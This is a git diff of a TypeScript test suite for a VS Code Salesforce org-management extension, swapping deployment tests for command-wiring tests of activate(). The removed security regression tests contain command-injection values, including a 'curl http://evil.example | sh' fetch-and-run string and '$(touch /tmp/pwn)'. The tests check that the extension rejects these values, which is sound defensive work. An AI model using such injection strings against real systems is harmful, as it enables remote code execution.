@@ -2,6 +2,9 @@ import * as assert from 'assert';
 import * as sinon from 'sinon';
 import * as vscode from 'vscode';
 import * as utilities from '../../utilities';
+import * as context from '../../context';
+import * as cliCommands from '../../cliCommands';
+import { OrgInfoPanel } from '../../orginfopanel';
 
 suite('Extension Test Suite', () => {
     let sandbox: sinon.SinonSandbox;
@@ -53,303 +56,91 @@ suite('Extension Test Suite', () => {
         assert.ok(pkg.contributes.commands.length >= 10);
     });
 
-    // TS-EXT-090: selectConfigFile shows quick pick
-    test('selectConfigFile — shows quick pick and returns selection', async () => {
-        const { selectConfigFile } = require('../../extension');
-        const stub = sandbox.stub(vscode.window, 'showQuickPick').resolves('dev-scratch-def.json' as any);
-        const result = await selectConfigFile(['dev-scratch-def.json', 'qa-scratch-def.json']);
-        assert.equal(result, 'dev-scratch-def.json');
-        assert.ok(stub.calledOnce);
-    });
+    // ---------------------------------------------------------------- activate(): command wiring
+    const INTERNAL_COMMANDS = ['sftk.logout', 'sftk.showOrgInfo', 'sftk.openOrgDeploymentStatus'];
 
-    // TS-EXT-091: selectConfigFile — user cancels
-    test('selectConfigFile — returns undefined when cancelled', async () => {
-        const { selectConfigFile } = require('../../extension');
-        sandbox.stub(vscode.window, 'showQuickPick').resolves(undefined);
-        const result = await selectConfigFile(['file.json']);
-        assert.equal(result, undefined);
-    });
-
-    // TS-EXT-100: refreshOrgList delegates to orgDataProvider
-    test('refreshOrgList — can be called without error', () => {
-        const { refreshOrgList, getOrgDataProvider } = require('../../extension');
-        const provider = getOrgDataProvider();
-        if (!provider) {
-            // Extension not activated in test workspace — skip
-            return;
-        }
-        assert.doesNotThrow(() => refreshOrgList());
-    });
-
-    // TS-EXT-080: executeDeployment — user cancels warning
-    test('executeDeployment — returns when user cancels', async () => {
-        const { executeDeployment } = require('../../extension');
-        sandbox.stub(vscode.window, 'showWarningMessage').resolves(undefined);
-        const cpExecStub = sandbox.stub(require('child_process'), 'execFile');
-        const orgInfo = { orgId: '00D', username: 'test@test.com', alias: 'test' };
-        await executeDeployment(orgInfo, true);
-        assert.ok(cpExecStub.notCalled);
-    });
-
-    // TS-EXT-081: executeDeployment — test only includes -c flag
-    test('executeDeployment — test only mode includes -c flag', async () => {
-        const { executeDeployment } = require('../../extension');
-        sandbox.stub(vscode.window, 'showWarningMessage').resolves('Yes' as any);
-        sandbox.stub(utilities, 'getDefaultPackageDirectory').returns('force-app');
-        const cp = require('child_process');
-        const cpExecStub = sandbox.stub(cp, 'execFile').callsFake((...args: any[]) => {
-            const cb = args[args.length - 1];
-            if (typeof cb === 'function') {
-                cb(null, JSON.stringify({ status: 0, result: { status: 'Succeeded' } }), '');
-            }
-        });
-        sandbox.stub(vscode.window, 'withProgress').callsFake(async (_opts: any, task: any) => {
-            await task({ report: () => {} }, {});
-        });
-
-        const orgInfo = { orgId: '00D', username: 'test@test.com', alias: 'test' };
-        await executeDeployment(orgInfo, true);
-        assert.ok(cpExecStub.calledOnce);
-        const cmd = cpExecStub.firstCall.args[1].join(' ');
-        assert.ok(cmd.includes('-c'), `Command should include -c flag: ${cmd}`);
-        assert.ok(cmd.includes('-l RunLocalTests'));
-    });
-
-    // TS-EXT-082: executeDeployment — real deployment does not include -c
-    test('executeDeployment — real deployment does not include -c flag', async () => {
-        const { executeDeployment } = require('../../extension');
-        sandbox.stub(vscode.window, 'showWarningMessage').resolves('Yes' as any);
-        sandbox.stub(utilities, 'getDefaultPackageDirectory').returns('force-app');
-        const cp = require('child_process');
-        const cpExecStub = sandbox.stub(cp, 'execFile').callsFake((...args: any[]) => {
-            const cb = args[args.length - 1];
-            if (typeof cb === 'function') {
-                cb(null, JSON.stringify({ status: 0, result: { status: 'Succeeded' } }), '');
-            }
-        });
-        sandbox.stub(vscode.window, 'withProgress').callsFake(async (_opts: any, task: any) => {
-            await task({ report: () => {} }, {});
-        });
-
-        const orgInfo = { orgId: '00D', username: 'test@test.com', alias: 'test' };
-        await executeDeployment(orgInfo, false);
-        const cmd = cpExecStub.firstCall.args[1].join(' ');
-        assert.ok(!cmd.includes(' -c '), `Command should not include -c flag: ${cmd}`);
-    });
-
-    // TS-EXT-086: executeDeployment uses default package directory
-    test('executeDeployment — uses package directory from sfdx-project.json', async () => {
-        const { executeDeployment } = require('../../extension');
-        sandbox.stub(vscode.window, 'showWarningMessage').resolves('Yes' as any);
-        sandbox.stub(utilities, 'getDefaultPackageDirectory').returns('my-packages');
-        const cp = require('child_process');
-        const cpExecStub = sandbox.stub(cp, 'execFile').callsFake((...args: any[]) => {
-            const cb = args[args.length - 1];
-            if (typeof cb === 'function') {
-                cb(null, JSON.stringify({ status: 0, result: { status: 'Succeeded' } }), '');
-            }
-        });
-        sandbox.stub(vscode.window, 'withProgress').callsFake(async (_opts: any, task: any) => {
-            await task({ report: () => {} }, {});
-        });
-
-        const orgInfo = { orgId: '00D', username: 'test@test.com', alias: 'test' };
-        await executeDeployment(orgInfo, true);
-        const cmd = cpExecStub.firstCall.args[1].join(' ');
-        assert.ok(cmd.includes('-d my-packages'), `Command should use package dir: ${cmd}`);
-    });
-
-    // TS-EXT-083: executeDeployment — successful shows info
-    test('executeDeployment — success shows info notification', async () => {
-        const { executeDeployment } = require('../../extension');
-        sandbox.stub(vscode.window, 'showWarningMessage').resolves('Yes' as any);
-        sandbox.stub(utilities, 'getDefaultPackageDirectory').returns('force-app');
-        const cp = require('child_process');
-        sandbox.stub(cp, 'execFile').callsFake((...args: any[]) => {
-            const cb = args[args.length - 1];
-            if (typeof cb === 'function') {
-                cb(null, JSON.stringify({ status: 0, result: { status: 'Succeeded' } }), '');
-            }
-        });
-        const infoStub = sandbox.stub(utilities, 'promptAndShowInfoLog');
-        sandbox.stub(vscode.window, 'withProgress').callsFake(async (_opts: any, task: any) => {
-            await task({ report: () => {} }, {});
-        });
-
-        const orgInfo = { orgId: '00D', username: 'test@test.com', alias: 'test' };
-        await executeDeployment(orgInfo, true);
-        assert.ok(infoStub.calledOnce);
-        assert.ok(infoStub.firstCall.args[0].includes('Succeeded'));
-    });
-
-    // TS-EXT-084: executeDeployment — CLI error shows error
-    test('executeDeployment — CLI error shows error notification', async () => {
-        const { executeDeployment } = require('../../extension');
-        sandbox.stub(vscode.window, 'showWarningMessage').resolves('Yes' as any);
-        sandbox.stub(utilities, 'getDefaultPackageDirectory').returns('force-app');
-        const cp = require('child_process');
-        sandbox.stub(cp, 'execFile').callsFake((...args: any[]) => {
-            const cb = args[args.length - 1];
-            if (typeof cb === 'function') {
-                cb('error', '', JSON.stringify({ message: 'Deploy failed', commandName: 'deploy' }));
-            }
-        });
-        const errorStub = sandbox.stub(utilities, 'promptAndShowErrorLog');
-        sandbox.stub(vscode.window, 'withProgress').callsFake(async (_opts: any, task: any) => {
-            await task({ report: () => {} }, {});
-        });
-
-        const orgInfo = { orgId: '00D', username: 'test@test.com', alias: 'test' };
-        await executeDeployment(orgInfo, true);
-        assert.ok(errorStub.calledOnce);
-    });
-
-    // TS-EXT-085: executeDeployment — JSON parse error
-    test('executeDeployment — invalid JSON shows parse error', async () => {
-        const { executeDeployment } = require('../../extension');
-        sandbox.stub(vscode.window, 'showWarningMessage').resolves('Yes' as any);
-        sandbox.stub(utilities, 'getDefaultPackageDirectory').returns('force-app');
-        const cp = require('child_process');
-        sandbox.stub(cp, 'execFile').callsFake((...args: any[]) => {
-            const cb = args[args.length - 1];
-            if (typeof cb === 'function') {
-                cb(null, 'not valid json', '');
-            }
-        });
-        const errorStub = sandbox.stub(utilities, 'promptAndShowErrorLog');
-        sandbox.stub(vscode.window, 'withProgress').callsFake(async (_opts: any, task: any) => {
-            await task({ report: () => {} }, {});
-        });
-
-        const orgInfo = { orgId: '00D', username: 'test@test.com', alias: 'test' };
-        await executeDeployment(orgInfo, true);
-        assert.ok(errorStub.calledOnce);
-        assert.ok(errorStub.firstCall.args[0].includes('JSON output parsing'));
-    });
-
-    // TS-EXT-060: setScratch uses alias when available
-    test('setScratch — uses alias in config command', async () => {
-        const { setScratch, getOrgDataProvider } = require('../../extension');
-        const provider = getOrgDataProvider();
-        if (!provider) { return; } // Extension not activated in test workspace
-
-        const cp = require('child_process');
-        const cpExecStub = sandbox.stub(cp, 'execFile').callsFake((...args: any[]) => {
-            const cb = args.find((a: any) => typeof a === 'function');
-            if (typeof cb === 'function') { cb(null, 'ok', ''); }
-        });
-        const { Org } = require('../../orgdataprovider');
-        const orgInfo = {
-            orgId: '00D', username: 'test@test.com', alias: 'my-scratch',
-            isDevHub: false, connectedStatus: 'Connected', accessToken: 'T',
-            snapshot: '', isExpired: false, expirationDate: '', signupUsername: '',
-            defaultMarker: '', isDefaultDevHubUsername: false, devHubUsername: '', devHubOrgId: '',
-            instanceUrl: '', loginUrl: ''
-        };
-        const org = new Org(orgInfo, '/tmp');
-        org.alias = 'my-scratch';
-
-        sandbox.stub(provider, 'setNewDefault').resolves();
-        sandbox.stub(provider, 'populateOrgList').returns(undefined as any);
-
-        await setScratch(org);
-        assert.ok(cpExecStub.called);
-        const cmd = cpExecStub.firstCall.args[1].join(' ');
-        assert.ok(cmd.includes('target-org=my-scratch'), `Expected alias in command: ${cmd}`);
-    });
-
-    // TS-EXT-061: setScratch uses username when no alias
-    test('setScratch — uses username when no alias', async () => {
-        const { setScratch, getOrgDataProvider } = require('../../extension');
-        const provider = getOrgDataProvider();
-        if (!provider) { return; } // Extension not activated in test workspace
-
-        const cp = require('child_process');
-        const cpExecStub = sandbox.stub(cp, 'execFile').callsFake((...args: any[]) => {
-            const cb = args.find((a: any) => typeof a === 'function');
-            if (typeof cb === 'function') { cb(null, 'ok', ''); }
-        });
-        const { Org } = require('../../orgdataprovider');
-        const orgInfo = {
-            orgId: '00D', username: 'test@test.com', alias: '',
-            isDevHub: false, connectedStatus: 'Connected', accessToken: 'T',
-            snapshot: '', isExpired: false, expirationDate: '', signupUsername: '',
-            defaultMarker: '', isDefaultDevHubUsername: false, devHubUsername: '', devHubOrgId: '',
-            instanceUrl: '', loginUrl: ''
-        };
-        const org = new Org(orgInfo, '/tmp');
-
-        sandbox.stub(provider, 'setNewDefault').resolves();
-        sandbox.stub(provider, 'populateOrgList').returns(undefined as any);
-
-        await setScratch(org);
-        assert.ok(cpExecStub.called);
-        const cmd = cpExecStub.firstCall.args[1].join(' ');
-        assert.ok(cmd.includes('target-org=test@test.com'), `Expected username in command: ${cmd}`);
-    });
-
-    // Security regression tests -------------------------------------------------------------------
-
-    function stubDeploymentEnvironment(packageDir: string | undefined) {
-        sandbox.stub(vscode.window, 'showWarningMessage').resolves('Yes' as any);
-        sandbox.stub(utilities, 'getDefaultPackageDirectory').returns(packageDir);
-        const execFileStub = sandbox.stub(require('child_process'), 'execFile').callsFake((...args: any[]) => {
-            const cb = args.find((a: any) => typeof a === 'function');
-            cb(null, JSON.stringify({ status: 0, result: { status: 'Succeeded' } }), '');
-        });
-        sandbox.stub(vscode.window, 'withProgress').callsFake((async (_opts: any, task: any) => task({ report: () => {} }, {})) as any);
-        sandbox.stub(utilities, 'promptAndShowInfoLog');
-        return execFileStub;
+    function activateWithStubs() {
+        const handlers: { [command: string]: (...args: any[]) => any } = {};
+        sandbox.stub(vscode.commands, 'registerCommand').callsFake(((command: string, handler: any) => { handlers[command] = handler; return { dispose() { } }; }) as any);
+        const registerTree = sandbox.stub(vscode.window, 'registerTreeDataProvider').returns({ dispose() { } } as any);
+        const executeCommand = sandbox.stub(vscode.commands, 'executeCommand');
+        sandbox.stub(utilities, 'getWorkspaceRoot').returns('/tmp');
+        sandbox.stub(require('child_process'), 'execFile').callsFake((...args: any[]) => args.find((a: any) => typeof a === 'function')(null, JSON.stringify({ status: 0, result: { nonScratchOrgs: [], scratchOrgs: [] } }), ''));
+        const fakeContext: any = { extensionPath: '/ext/path', subscriptions: [] };
+        require('../../extension').activate(fakeContext);
+        return { handlers, registerTree, executeCommand, fakeContext };
     }
 
-    test('executeDeployment — passes an exact argv (no shell string)', async () => {
-        const { executeDeployment } = require('../../extension');
-        const execFileStub = stubDeploymentEnvironment('force-app');
-        await executeDeployment({ orgId: '00D', username: 'test@test.com', alias: 'test' }, true);
-        assert.strictEqual(execFileStub.firstCall.args[0], process.platform === 'win32' ? 'sf.cmd' : 'sf');
-        if (process.platform !== 'win32') {
-            assert.deepStrictEqual(execFileStub.firstCall.args[1],
-                ['project', 'deploy', 'start', '-d', 'force-app', '-l', 'RunLocalTests', '-o', 'test@test.com', '-c', '-w', '90', '--json']);
+    teardown(() => {
+        context.setOrgDataProvider(undefined);
+    });
+
+    test('activate — registers every contributed and internal command, once', () => {
+        const pkg = JSON.parse(require('fs').readFileSync(require('path').join(__dirname, '..', '..', '..', 'package.json'), 'utf-8'));
+        const { handlers, fakeContext } = activateWithStubs();
+        const expected = pkg.contributes.commands.map((c: any) => c.command).concat(INTERNAL_COMMANDS).sort();
+        assert.deepStrictEqual(Object.keys(handlers).sort(), expected);
+        assert.strictEqual(fakeContext.subscriptions.length, expected.length, 'every registration is disposed with the extension');
+    });
+
+    test('activate — publishes context and provider, registers the tree and enables the view', () => {
+        const { registerTree, executeCommand } = activateWithStubs();
+        assert.strictEqual(context.getExtensionPath(), '/ext/path');
+        assert.ok(context.getOrgDataProvider());
+        assert.ok(registerTree.calledOnceWith('connected-orgs', context.getOrgDataProvider() as any));
+        assert.ok(executeCommand.calledWith('setContext', 'sftkEnabled', true));
+    });
+
+    test('activate — commands are routed to the right implementation with the right arguments', async () => {
+        const stubs: { [name: string]: sinon.SinonStub } = {};
+        for (const name of ['deleteScratch', 'openOrg', 'setScratch', 'setDevHub', 'refreshOrgList', 'deleteScratchFromPalette']) {
+            stubs[name] = sandbox.stub(cliCommands, name as any).resolves();
         }
+        const create = sandbox.stub(cliCommands, 'createScratch').returns((() => 'create') as any);
+        const purge = sandbox.stub(cliCommands, 'purgeScratchOrgs').returns((() => 'purge') as any);
+        const { handlers } = activateWithStubs();
+        const node: any = { username: 'a@b.com' };
+        await handlers['sftk.deleteScratch'](node);
+        await handlers['sftk.openOrg'](node);
+        await handlers['sftk.openOrgSetup'](node);
+        await handlers['sftk.openOrgDeploymentStatus'](node);
+        await handlers['sftk.setScratch'](node);
+        await handlers['sftk.setDevHub'](node);
+        await handlers['sftk.refreshExplorer']();
+        await handlers['sftk.deleteScratchPalette']();
+        assert.ok(stubs.deleteScratch.calledOnceWith(node));
+        assert.deepStrictEqual(stubs.openOrg.getCalls().map(c => c.args[1]), [undefined, '/lightning/setup/SetupOneHome/home', '/lightning/setup/DeployStatus/home']);
+        assert.ok(stubs.setScratch.calledOnceWith(node));
+        assert.ok(stubs.setDevHub.calledOnceWith(node));
+        assert.ok(stubs.refreshOrgList.calledOnce);
+        assert.ok(stubs.deleteScratchFromPalette.calledOnce);
+        assert.strictEqual(handlers['sftk.createScratch'](), 'create');
+        assert.strictEqual(handlers['sftk.createScratchPalette'](), 'create');
+        assert.strictEqual(handlers['sftk.purgeExpiredScratchOrgs'](), 'purge');
+        assert.ok(create.calledTwice && purge.calledOnce);
     });
 
-    test('executeDeployment — malicious package directory from sfdx-project.json is never executed', async () => {
-        const { executeDeployment } = require('../../extension');
-        for (const dir of ['x; curl http://evil.example | sh', '$(touch /tmp/pwn)', '../../etc', '/etc', '--json', '`id`', 'a && b', '', undefined]) {
-            const execFileStub = stubDeploymentEnvironment(dir as any);
-            const showError = sandbox.stub(vscode.window, 'showErrorMessage');
-            await executeDeployment({ orgId: '00D', username: 'test@test.com', alias: 'test' }, false);
-            assert.ok(execFileStub.notCalled, `directory ${JSON.stringify(dir)} must be rejected`);
-            assert.ok(showError.calledOnce);
-            sandbox.restore();
-            sandbox = sinon.createSandbox();
-        }
+    test('activate — logout closes the info panel only when the logout succeeded', async () => {
+        const logout = sandbox.stub(cliCommands, 'logout');
+        const dispose = sandbox.stub(OrgInfoPanel, 'disposeIfVisible');
+        const { handlers } = activateWithStubs();
+        logout.resolves(false);
+        await handlers['sftk.logout']({ username: 'a@b.com' });
+        assert.ok(dispose.notCalled);
+        logout.resolves(true);
+        await handlers['sftk.logout']({ username: 'a@b.com' });
+        assert.ok(dispose.calledOnce);
     });
 
-    test('executeDeployment — malicious username is never executed', async () => {
-        const { executeDeployment } = require('../../extension');
-        const execFileStub = stubDeploymentEnvironment('force-app');
-        sandbox.stub(vscode.window, 'showErrorMessage');
-        await executeDeployment({ orgId: '00D', username: 'u@x.com; touch /tmp/pwn', alias: 'test' }, true);
-        assert.ok(execFileStub.notCalled);
+    test('activate — showOrgInfo opens the panel for the given org', () => {
+        const createOrShow = sandbox.stub(OrgInfoPanel, 'createOrShow');
+        const { handlers } = activateWithStubs();
+        const info: any = { orgId: '00D', username: 'a@b.com' };
+        handlers['sftk.showOrgInfo'](info);
+        assert.ok(createOrShow.calledOnceWith(info));
     });
 
-    test('executeDeployment — CLI not installed (non JSON error) does not throw and reports', async () => {
-        const { executeDeployment } = require('../../extension');
-        const execFileStub = stubDeploymentEnvironment('force-app');
-        execFileStub.callsFake((...args: any[]) => args.find((a: any) => typeof a === 'function')(Object.assign(new Error('spawn sf ENOENT'), { code: 'ENOENT' }), '', ''));
-        const errorStub = sandbox.stub(utilities, 'promptAndShowErrorLog');
-        await executeDeployment({ orgId: '00D', username: 'test@test.com', alias: 'test' }, true);
-        assert.ok(errorStub.calledOnce);
-    });
-
-    test('setScratch — rejects a malicious username before touching the CLI', async () => {
-        const { setScratch } = require('../../extension');
-        const execFileStub = sandbox.stub(require('child_process'), 'execFile');
-        const showError = sandbox.stub(vscode.window, 'showErrorMessage');
-        await setScratch({ username: 'x@y.com && touch /tmp/pwn', alias: 'ok' });
-        await setScratch({ username: '--help', alias: '' });
-        assert.ok(execFileStub.notCalled);
-        assert.strictEqual(showError.callCount, 2);
+    test('deactivate — can be called', () => {
+        assert.doesNotThrow(() => require('../../extension').deactivate());
     });
 });
